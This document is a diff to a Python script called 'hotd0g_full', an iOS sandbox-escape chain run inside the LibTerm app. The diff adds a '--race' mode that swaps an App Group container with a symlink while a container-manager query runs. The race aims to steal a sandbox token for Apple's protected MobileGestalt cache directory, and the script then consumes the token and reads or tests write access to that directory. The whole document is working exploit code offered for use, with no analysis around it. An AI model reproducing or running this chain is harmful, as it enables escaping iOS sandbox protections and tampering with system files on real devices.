@@ -1,9 +1,10 @@
 #!/usr/bin/env python3
 # hotd0g full chain for iOS / LibTerm.
-# v1.5: + --adv splork legacy App Group symlink route to SystemGroup MobileGestalt Caches.
+# v1.6: + --race (splork container swap race for iOS 27.3+).
 # Usage:  python3 hotd0g_full.py --version
 #         python3 hotd0g_full.py --probe
 #         python3 hotd0g_full.py --adv
+#         python3 hotd0g_full.py --race
 #         python3 hotd0g_full.py [target]
 
 import ctypes
@@ -11,11 +12,13 @@ import os
 import sys
 import threading
 
-VERSION = "1.5"
+VERSION = "1.6"
 
 if len(sys.argv) > 1 and sys.argv[1] == "--version":
     print("hotd0g_full v" + VERSION)
     sys.exit(0)
+
+RACE = "--race" in sys.argv[1:]
 
 c_void = ctypes.c_void_p
 
@@ -479,7 +482,7 @@ def consume(scope):
     return h
 
 
-# ================= optional route: SystemGroup MobileGestalt (splork) =================
+# ================= optional route: SystemGroup MobileGestalt (splork legacy) =================
 if "--adv" in sys.argv[1:]:
     MG_CACHES = "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches"
     try:
@@ -655,7 +658,10 @@ domain = parts[3]
 log("[*] blob length:", len(blob), " domain:", domain)
 
 # ================= phase 4: forge bookmark for the target =================
-TARGET = sys.argv[1] if len(sys.argv) > 1 else "/private/var/mobile/Containers/Data/Application"
+if RACE:
+    TARGET = "/private/var/mobile/Containers/Shared/AppGroup"
+else:
+    TARGET = sys.argv[1] if len(sys.argv) > 1 else "/private/var/mobile/Containers/Data/Application"
 MEDIA = "/private/var/mobile/Media"
 CONT = "/private/var/mobile/Containers"
 LIB = "/private/var/mobile/Library"
@@ -710,3 +716,224 @@ try:
 except Exception as ex:
     log("[-] listdir failed:", repr(ex))
 log("[*] done")
+
+# ================= --race: SystemGroup MobileGestalt via App Group swap (27.3+) =================
+if RACE:
+    import time
+    import random
+    import stat
+    AP = "/private/var/mobile/Containers/Shared/AppGroup"
+    MGC = "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache"
+    MGG = MGC + "/Library/Caches"
+    log("\n===== RACE: SystemGroup MobileGestalt via App Group container swap =====")
+
+    try:
+        CM = ctypes.CDLL("/usr/lib/system/libsystem_containermanager.dylib")
+    except OSError as ex:
+        sys.exit("[!] containermanager: %r" % (ex,))
+    CM.container_query_create.restype = c_void
+    CM.container_query_create.argtypes = []
+    CM.container_query_free.argtypes = [c_void]
+    CM.container_query_set_class.argtypes = [c_void, ctypes.c_uint64]
+    CM.container_query_set_group_identifiers.argtypes = [c_void, c_void]
+    CM.container_query_operation_set_part.argtypes = [c_void, ctypes.c_uint64]
+    CM.container_query_operation_set_flags.argtypes = [c_void, ctypes.c_uint64]
+    CM.container_query_get_single_result.restype = c_void
+    CM.container_query_get_single_result.argtypes = [c_void]
+    CM.container_object_get_path.restype = ctypes.c_char_p
+    CM.container_object_get_path.argtypes = [c_void]
+    CM.container_copy_sandbox_token.restype = c_void
+    CM.container_copy_sandbox_token.argtypes = [c_void]
+    libc = ctypes.CDLL("/usr/lib/libSystem.B.dylib")
+    libc.free.argtypes = [c_void]
+
+    def _garr(g):
+        arr = libxpc.xpc_array_create(None, 0)
+        st = libxpc.xpc_string_create(g.encode())
+        libxpc.xpc_array_append_value(arr, st)
+        return arr
+
+    def _q(g, part, flags):
+        q = CM.container_query_create()
+        if not q:
+            return None, None
+        CM.container_query_set_class(q, 7)
+        CM.container_query_set_group_identifiers(q, _garr(g))
+        CM.container_query_operation_set_part(q, part)
+        CM.container_query_operation_set_flags(q, flags)
+        res = CM.container_query_get_single_result(q)
+        path = None
+        if res:
+            pp = CM.container_object_get_path(res)
+            if pp:
+                path = pp.decode("utf-8", "replace")
+        tok = None
+        if res:
+            tp = CM.container_copy_sandbox_token(res)
+            if tp:
+                tok = ctypes.string_at(tp).decode("utf-8", "replace")
+                libc.free(tp)
+        CM.container_query_free(q)
+        return path, tok
+
+    chosen = None
+    for grp in ("group.libterm", "group.libtermbin"):
+        p, _ = _q(grp, 0, 0x900000001)
+        log("[*] race group", grp, "container:", p)
+        if p:
+            chosen = (grp, p)
+            break
+    if not chosen:
+        sys.exit("[-] no App Group container found")
+    grp, container = chosen
+    backup = AP + "/.hotd0g_swap_backup_" + os.path.basename(container)
+
+    # recover leftovers from an interrupted attempt
+    try:
+        if os.path.islink(container):
+            os.unlink(container)
+        if os.path.exists(backup) and not os.path.exists(container):
+            os.rename(backup, container)
+            log("[*] recovered stale swap backup")
+    except OSError as ex:
+        log("[!] stale backup recovery:", repr(ex))
+
+    tst = AP + "/.hotd0g_perm_%d" % os.getpid()
+    try:
+        if os.path.lexists(tst):
+            os.unlink(tst)
+        os.symlink("/private/tmp", tst)
+        os.unlink(tst)
+        pw = True
+    except OSError as ex:
+        pw = False
+        log("[!] parentWrite:", repr(ex))
+    log("[*] parentWrite symlink:", pw)
+    if not pw:
+        sys.exit("[-] no write in AppGroup parent (hotd0g grant failed?)")
+
+    token = None
+    try:
+        for attempt in range(120):
+            if os.path.islink(container):
+                os.unlink(container)
+            if os.path.exists(backup) and not os.path.exists(container):
+                os.rename(backup, container)
+            try:
+                st = os.lstat(container)
+                if not stat.S_ISDIR(st.st_mode):
+                    log("[!] container is not a dir; stopping")
+                    break
+            except OSError as ex:
+                log("[!] lstat container:", repr(ex))
+                break
+
+            try:
+                libdir = container + "/Library"
+                os.makedirs(libdir, exist_ok=True)
+                caches = libdir + "/Caches"
+                if os.path.islink(caches):
+                    os.unlink(caches)
+                if not os.path.exists(caches):
+                    os.mkdir(caches)
+                elif not os.path.isdir(caches):
+                    os.unlink(caches)
+                    os.mkdir(caches)
+            except OSError as ex:
+                log("[!] ensure real Caches:", repr(ex))
+                break
+
+            delay = attempt * 2 + random.randint(0, 1)
+            sym = AP + "/.hotd0g_sw_%d_%d" % (os.getpid(), attempt)
+            if os.path.lexists(sym):
+                os.unlink(sym)
+            try:
+                os.symlink(MGC, sym)
+            except OSError as ex:
+                log("[!] symlink:", repr(ex))
+                break
+
+            ready = threading.Event()
+            out = {}
+
+            def worker():
+                q = CM.container_query_create()
+                if not q:
+                    ready.set()
+                    return
+                CM.container_query_set_class(q, 7)
+                CM.container_query_set_group_identifiers(q, _garr(grp))
+                CM.container_query_operation_set_part(q, 3)
+                CM.container_query_operation_set_flags(q, 0xA300000000)
+                ready.set()
+                res = CM.container_query_get_single_result(q)
+                if res:
+                    pp = CM.container_object_get_path(res)
+                    if pp:
+                        out["path"] = pp.decode("utf-8", "replace")
+                    tp = CM.container_copy_sandbox_token(res)
+                    if tp:
+                        out["token"] = ctypes.string_at(tp).decode("utf-8", "replace")
+                        libc.free(tp)
+                CM.container_query_free(q)
+
+            th = threading.Thread(target=worker)
+            th.start()
+            ready.wait(5)
+            t0 = time.perf_counter()
+            while (time.perf_counter() - t0) * 1000000.0 < delay:
+                pass
+            moved = False
+            linked = False
+            try:
+                os.rename(container, backup)
+                moved = True
+                os.rename(sym, container)
+                linked = True
+            except OSError as ex:
+                log("[!] swap:", repr(ex))
+            th.join(10)
+            try:
+                if linked and os.path.islink(container):
+                    os.unlink(container)
+                if os.path.lexists(sym):
+                    os.unlink(sym)
+                if moved and os.path.exists(backup) and not os.path.exists(container):
+                    os.rename(backup, container)
+            except OSError as ex:
+                log("[!] cleanup:", repr(ex))
+
+            tok = out.get("token")
+            path = out.get("path")
+            log("attempt %d delay=%d path=%s token=%s" % (
+                attempt, delay, path, "yes" if tok else "no"))
+            if tok and "systemgroup.com.apple.mobilegestaltcache" in tok:
+                token = tok
+                log("[*] RACE WIN token path:",
+                    next((p for p in tok.split(";") if p.startswith("/")), "?"))
+                log("[*] token preview:", tok[:200])
+                break
+    finally:
+        try:
+            if os.path.islink(container):
+                os.unlink(container)
+            if os.path.exists(backup) and not os.path.exists(container):
+                os.rename(backup, container)
+                log("[*] restored original container")
+        except OSError as ex:
+            log("[!] final restore:", repr(ex))
+
+    if not token:
+        sys.exit("[-] race: no MobileGestalt token")
+    h = _consume(token.encode()) if _consume else -1
+    log("[*] race consume handle:", h)
+    log("[*] MG caches exists=%s readable=%s writable=%s" % (
+        os.path.exists(MGG), os.access(MGG, os.R_OK), os.access(MGG, os.W_OK)))
+    try:
+        log("[+] MG caches listdir:", os.listdir(MGG)[:10])
+        pl = MGG + "/com.apple.MobileGestalt.plist"
+        log("[*] plist exists:", os.path.exists(pl),
+            "size:", os.path.getsize(pl) if os.path.exists(pl) else -1)
+    except Exception as ex:
+        log("[-] MG listdir:", repr(ex))
+    sys.exit(0)
